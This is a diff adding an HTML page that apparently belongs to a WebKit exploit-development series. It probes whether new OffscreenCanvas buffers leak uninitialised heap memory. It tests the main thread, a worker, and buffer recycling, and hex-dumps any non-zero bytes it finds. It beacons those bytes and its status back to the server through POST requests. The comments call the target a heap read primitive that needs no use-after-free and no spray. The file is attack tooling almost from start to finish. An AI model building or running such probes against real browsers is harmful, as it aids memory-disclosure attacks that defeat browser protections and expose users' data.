@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>p823 offscreencanvas</title></head>
+<body><div id="verdict">running</div>
+<script>
+'use strict';
+/* p823: does a fresh OffscreenCanvas hand back memory it never initialised?
+
+   P3 of docs/WEBKIT_INFO_LEAK_STRATEGY.md, the only untested item left there.
+   A canvas back store is a large heap allocation; if the allocator does not
+   zero it, getImageData returns whatever the previous owner left, which is a
+   heap read primitive that needs no UAF and no spray. Every pixel of a fresh
+   2D context must be 0,0,0,0, so any non-zero byte is engine memory.
+
+   Three shapes, each independent:
+     [A] OffscreenCanvas on the main thread, allocate -> read -> count non-zero
+     [B] the same in a worker, transferred back through transferToImageBitmap
+     [C] allocate, drop, allocate again at the same size, read --- the recycle
+   Nothing here frees a live object, so a failure is a throw or a wrong count,
+   not a WebProcess death. */
+var UID=(function(){var s='',a='ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
+  for(var i=0;i<6;i++) s+=a[(Math.random()*a.length)|0]; return s;})();
+function b(m){ try{ var x=new XMLHttpRequest(); x.open('POST','/beacon/P823-'+m,false); x.send('u='+UID); }catch(e){} }
+function verd(k,t){ var v=document.getElementById('verdict'); v.style.background=(k==='ok')?'#e3f5e6':'#fde2e1'; v.innerHTML=t; }
+
+var W=256,H=256;
+function scan(img){
+  var d=img.data, nz=0, first=-1, maxv=0;
+  for(var i=0;i<d.length;i++){
+    if(d[i]!==0){ nz++; if(first<0) first=i; if(d[i]>maxv) maxv=d[i]; }
+  }
+  return {nz:nz, first:first, maxv:maxv, len:d.length};
+}
+function hexat(img,i,n){
+  var d=img.data, s='';
+  for(var k=0;k<n && i+k<d.length;k++){ s+=('0'+d[i+k].toString(16)).slice(-2); }
+  return s;
+}
+
+function go(){
+  b('BOOT-u='+UID+',rs='+document.readyState);
+  b('HAS-offscreen='+(typeof OffscreenCanvas)+',imagebitmap='+(typeof createImageBitmap));
+
+  /* [A] main thread */
+  try{
+    var c=new OffscreenCanvas(W,H);
+    var g=c.getContext('2d');
+    b('A-ctx='+(g?'ok':'null'));
+    if(g){
+      var im=g.getImageData(0,0,W,H);
+      var s=scan(im);
+      b('A-scan-nz='+s.nz+',first='+s.first+',maxv='+s.maxv+',len='+s.len);
+      if(s.nz) b('A-DUMP='+hexat(im,s.first,48));
+      /* write a known pattern, read it back: proves readback is not just zeroed */
+      g.fillStyle='#ff00ff'; g.fillRect(0,0,8,8);
+      var im2=g.getImageData(0,0,8,8);
+      b('A-writerb='+(im2.data[0]===255&&im2.data[1]===0&&im2.data[2]===255?'ok':('bad-'+im2.data[0]+','+im2.data[1]+','+im2.data[2])));
+    }
+  }catch(e){ b('A-THROW-'+String(e&&e.name)+':'+String(e&&e.message).slice(0,60)); }
+
+  /* [C] recycle: same size twice, the second read is the interesting one */
+  try{
+    var c1=new OffscreenCanvas(W,H); var g1=c1.getContext('2d');
+    g1.fillStyle='#123456'; g1.fillRect(0,0,W,H);
+    var keep=g1.getImageData(0,0,4,4);          /* keep a reference so GC cannot reclaim the first */
+    c1=null; g1=null;
+    var c2=new OffscreenCanvas(W,H); var g2=c2.getContext('2d');
+    var im3=g2.getImageData(0,0,W,H); var s3=scan(im3);
+    b('C-scan-nz='+s3.nz+',first='+s3.first+',maxv='+s3.maxv+',kept='+keep.data[0]);
+    if(s3.nz) b('C-DUMP='+hexat(im3,s3.first,48));
+  }catch(e){ b('C-THROW-'+String(e&&e.name)); }
+
+  /* [B] worker, if workers exist at all */
+  var src='onmessage=function(e){' +
+    'var W=e.data.w,H=e.data.h,out=[];' +
+    'for(var t=0;t<4;t++){' +
+      'var c=new OffscreenCanvas(W,H), g=c.getContext("2d");' +
+      'var d=g.getImageData(0,0,W,H).data, nz=0, f=-1, mv=0;' +
+      'for(var i=0;i<d.length;i++){ if(d[i]!==0){nz++; if(f<0)f=i; if(d[i]>mv)mv=d[i];} }' +
+      'out.push(nz+"/"+f+"/"+mv);' +
+    '}' +
+    'var c2=new OffscreenCanvas(W,H), g2=c2.getContext("2d");' +
+    'g2.fillStyle="#ff0000"; g2.fillRect(0,0,4,4);' +
+    'var bmp=c2.transferToImageBitmap();' +
+    'postMessage({rows:out, w:bmp.width, h:bmp.height, bmp:typeof bmp});' +
+  '};';
+  try{
+    var blob=new Blob([src],{type:'text/javascript'});
+    var url=URL.createObjectURL(blob);
+    var wk=new Worker(url);
+    var done=false;
+    wk.onmessage=function(e){
+      done=true;
+      var d=e.data;
+      b('B-worker-rows='+d.rows.join('|'));
+      b('B-bmp='+d.bmp+',w='+d.w+',h='+d.h);
+      fin();
+    };
+    wk.onerror=function(e){ if(!done) b('B-worker-err-'+(e&&e.message?String(e.message).slice(0,60):'unknown')); fin(); };
+    wk.postMessage({w:W,h:H});
+    setTimeout(function(){ if(!done){ b('B-worker-timeout'); fin(); } },4000);
+  }catch(e){ b('B-THROW-'+String(e&&e.name)+':'+String(e&&e.message).slice(0,60)); fin(); }
+}
+var finned=false;
+function fin(){ if(finned) return; finned=true; b('DONE'); verd('ok','p823 complete'); }
+
+if(document.readyState==='loading') document.addEventListener('DOMContentLoaded',function(){ setTimeout(go,20); });
+else setTimeout(go,20);
+</script>
+</body></html>
